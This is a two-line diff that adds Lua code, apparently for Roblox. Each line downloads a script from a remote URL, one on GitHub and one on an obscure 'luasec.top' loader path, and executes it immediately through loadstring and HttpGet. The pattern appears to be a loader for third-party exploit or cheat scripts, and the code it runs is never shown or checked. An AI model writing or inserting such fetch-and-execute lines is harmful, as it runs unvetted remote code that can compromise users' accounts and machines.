@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub096/Code/refs/heads/main/Dhhs"))()
+loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/2a5189795b567b29180775edfd46aef3.lua"))()
